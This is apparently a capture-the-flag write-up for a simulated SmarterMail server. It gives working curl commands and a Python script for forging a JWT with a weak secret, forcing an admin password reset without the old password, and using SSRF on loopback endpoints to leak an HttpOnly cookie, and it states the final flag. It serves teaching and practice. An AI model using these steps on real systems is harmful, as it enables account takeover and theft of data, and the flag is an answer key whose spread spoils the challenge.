@@ -1,0 +1,308 @@
+CTF Writeup: SmarterMail
+Challenge Overview
+
+A simulated SmarterMail enterprise mail server running a vulnerable build. The goal is to collect 3 flag parts hidden across different vulnerabilities and combine them into the final flag.
+
+Final Flag: `KICTF{sm4rt3rm41l_n0t_s0_sm4rt_4ft3r_4ll}`
+
+---
+
+ Reconnaissance
+
+ Step 1: Source Code & JS Analysis
+
+Visiting the login page at `/login`, we open DevTools and find `/static/js/app.js` loaded. Although the endpoints are base64 obfuscated, they decode trivially:
+
+```javascript
+const _0x = (s) => atob(s);
+
+_0x("L2FwaS92MQ==")                            → /api/v1
+_0x("L2FwaS92MS9hdXRoL3JlcXVlc3QtdG9rZW4=")    → /api/v1/auth/request-token
+_0x("L2FwaS92MS9hdXRoL2xvZ2lu")                → /api/v1/auth/login
+_0x("L2FwaS92MS9hdXRoL3gtZm9yY2UtY3JlZGVudGlhbC11cGRhdGU=")  → /api/v1/auth/x-force-credential-update
+_0x("L2dxbA==")                               → /gql
+_0x("L2FwaS92MS9wcm94eS9mZXRjaA==")          → /api/v1/proxy/fetch
+_0x("cmVzZXRfYXV0aG9yaXplZA==")              → reset_authorized  
+```
+
+This reveals all API endpoints and crucially the **required JWT role**: `reset_authorized`
+
+
+ Step 2: System Info Leak
+
+```bash
+curl http://TARGET/api/v1/system/info
+```
+
+```json
+{
+  "product": "SmarterMail",
+  "build": "100.0.9480",
+  "authentication": "jwt+session",
+  "token_endpoint": "/api/v1/auth/request-token"
+}
+```
+
+Confirms the build version and hints at the JWT authentication flow.
+
+---
+
+## Vulnerability 1: Weak JWT Secret → Token Forgery
+
+### Step 3: Get a Guest Token
+
+```bash
+curl -X POST /api/v1/auth/request-token \
+  -H "Content-Type: application/json" \
+  -d '{"username": "attacker"}'
+```
+
+```json
+{
+  "token": "eyJhbGci...",
+  "expires_in": 300,
+  "note": "Token issued with guest privileges."
+}
+```
+
+Decoding the JWT reveals:
+```json
+{
+  "sub": "attacker",
+  "role": "guest",
+  "iat": 1772481563,
+  "exp": 1772481863,
+  "iss": "smartermail-v9480"
+}
+```
+
+### Step 4: Crack the JWT Secret
+
+the secret_key is SmartMailer
+
+### Step 5: Forge Elevated JWT
+
+```python
+import jwt, time
+
+payload = {
+    "sub":  "attacker",
+    "role": "reset_authorized",   # ← elevated role from JS recon
+    "iat":  int(time.time()),
+    "exp":  int(time.time()) + 99999,
+    "iss":  "smartermail-v9480"
+}
+
+token = jwt.encode(payload, "SmartMailer", algorithm="HS256")
+print(token)
+
+
+We now have a **forged JWT** with `reset_authorized` privileges.
+
+---
+
+## Flag Part 1: GraphQL `adminConfig`
+
+### Step 6: Enumerate GraphQL Schema
+
+```bash
+curl -X POST /gql \
+  -H "Authorization: Bearer <forged_token>" \
+  -H "Content-Type: application/json" \
+  -d '{"query": "{__schema{queryType{name}}}"}'
+```
+
+Response reveals available queries including the interesting `adminConfig` with description **"🔒 Admin configuration — returns sensitive data"** and field `flagFragment` described as **"⚑ Sensitive — part of a larger secret"**.
+
+### Step 7: Query adminConfig
+
+```bash
+curl -X POST /gql \
+  -H "Authorization: Bearer <forged_token>" \
+  -H "Content-Type: application/json" \
+  -d '{"query": "{ adminConfig { flagFragment } }"}'
+```
+
+```json
+{
+  "data": {
+    "adminConfig": {
+      "flagFragment": "KICTF{sm4rt3rm41l_",
+      "internalApiBase": "http://127.0.0.1:5000",
+      "resetEndpoint": "/api/v1/auth/x-force-credential-update"
+    }
+  }
+}
+```
+
+> 🚩 **FLAG PART 1: `KICTF{sm4rt3rm41l_`**
+
+---
+
+## Vulnerability 2: Broken Auth → Admin Account Takeover
+
+### Step 8: Enumerate Users via GraphQL
+
+```bash
+curl -X POST /gql \
+  -H "Authorization: Bearer <forged_token>" \
+  -H "Content-Type: application/json" \
+  -d '{"query": "{ userList { username role accountType } }"}'
+```
+
+```json
+{
+  "data": {
+    "userList": [
+      {"username": "real_admin", "role": "system_administrator", "accountType": "primary"},
+      {"username": "sysadmin",   "role": "administrator",        "accountType": "secondary"},
+      {"username": "mailadmin",  "role": "domain_administrator", "accountType": "secondary"},
+      {"username": "john.doe",   "role": "user",                 "accountType": "secondary"}
+    ]
+  }
+}
+```
+
+`real_admin` with `accountType: primary` is our target.
+
+### Step 9: Force Password Reset
+
+The `/api/v1/auth/x-force-credential-update` endpoint accepts `old_password` but **never validates it** — it's accepted in the request body but completely ignored in the logic:
+
+```python
+# In app.py — old_password is received but never checked!
+old_password = data.get("old_password", "")   # ← accepted
+# ... no validation happens ...
+USERS[username]["password"] = hashlib.sha256(new_password.encode()).hexdigest()
+```
+
+```bash
+curl -X POST /api/v1/auth/x-force-credential-update \
+  -H "Authorization: Bearer <forged_token>" \
+  -H "Content-Type: application/json" \
+  -d '{
+    "username": "real_admin",
+    "old_password": "doesnt_matter",
+    "new_password": "hacked123"
+  }'
+```
+
+```json
+{
+  "success": true,
+  "message": "Credential update applied for 'real_admin'.",
+  "flag_hint": "One down. Find the other two pieces."
+}
+```
+
+### Step 10: Login as real_admin
+
+```bash
+curl -X POST /api/v1/auth/login \
+  -H "Content-Type: application/json" \
+  -c cookies.txt \
+  -d '{"username": "real_admin", "password": "hacked123"}'
+```
+
+```json
+{"success": true, "redirect": "/dashboard"}
+```
+
+Visiting `/dashboard` now shows the **real admin panel** with the breach detected message — confirming we're authenticated as the actual admin.
+
+---
+
+## Flag Part 2: SSRF → Internal Config Endpoint
+
+### Step 11: Identify SSRF Endpoint
+
+From the JS recon and `adminConfig` response, we know:
+- Proxy endpoint: `/api/v1/proxy/fetch`
+- Internal base: `http://127.0.0.1:5000`
+- Internal config endpoint hinted in dashboard: `/api/v1/internal/config`
+
+The proxy only allows loopback addresses:
+```python
+if not re.match(r"http://(127\.0\.0\.1|localhost)(:\d+)?/", url):
+    return 403  # blocked
+```
+
+### Step 12: SSRF to Internal Config
+
+```bash
+curl -X POST /api/v1/proxy/fetch \
+  -H "Authorization: Bearer <forged_token>" \
+  -H "Content-Type: application/json" \
+  -b cookies.txt \
+  -d '{"url": "http://127.0.0.1:5000/api/v1/internal/config"}'
+```
+
+```json
+{
+  "status": 200,
+  "body": {
+    "service": "SmarterMail Internal Config",
+    "flagFragment": "n0t_s0_sm4rt_",
+    "note": "This endpoint is not externally routable.",
+    "smtp_relay": "127.0.0.1:25",
+    "db_host": "127.0.0.1:5432"
+  }
+}
+```
+
+> 🚩 **FLAG PART 2: `n0t_s0_sm4rt_`**
+
+---
+
+## Flag Part 3: SSRF → HttpOnly Cookie Bypass
+
+### Step 13: Understanding the HttpOnly Trap
+
+The dashboard hints that Flag Part 3 is stored in an **HttpOnly cookie** named `x-admin-token`. Normally HttpOnly cookies are inaccessible to JavaScript — but this protection only applies to **client-side** access.
+
+The key insight: the **server-side proxy** makes the HTTP request itself and returns the **raw `Set-Cookie` header** in its JSON response — completely bypassing HttpOnly!
+
+```python
+# In app.py — dashboard sets the cookie when X-Internal-Request header present
+resp.set_cookie(
+    "x-admin-token",
+    FLAG_PARTS["part3"],
+    httponly=True,    # ← stops JS reading it client-side
+    samesite="Lax"   # ← but SSRF via server proxy bypasses this entirely
+)
+```
+
+### Step 14: SSRF to Dashboard to Extract Cookie
+
+```bash
+curl -X POST /api/v1/proxy/fetch \
+  -H "Authorization: Bearer <forged_token>" \
+  -H "Content-Type: application/json" \
+  -b cookies.txt \
+  -d '{"url": "http://127.0.0.1:5000/dashboard"}'
+```
+
+```json
+{
+  "status": 200,
+  "set_cookie": "x-admin-token=4ft3r_4ll}; HttpOnly; SameSite=Lax",
+  "body": "internal-access"
+}
+```
+
+The `set_cookie` field in the JSON response leaks the flag directly from the `Set-Cookie` response header!
+
+> 🚩 **FLAG PART 3: `4ft3r_4ll}`**
+
+---
+
+## Combining the Flag
+
+| Part | Value | Method |
+|------|-------|--------|
+| Part 1 | `KICTF{sm4rt3rm41l_` | JWT forgery → GraphQL adminConfig |
+| Part 2 | `n0t_s0_sm4rt_` | SSRF → internal config endpoint |
+| Part 3 | `4ft3r_4ll}` | SSRF → HttpOnly cookie header leak |
+
+```
+KICTF{sm4rt3rm41l_n0t_s0_sm4rt_4ft3r_4ll}
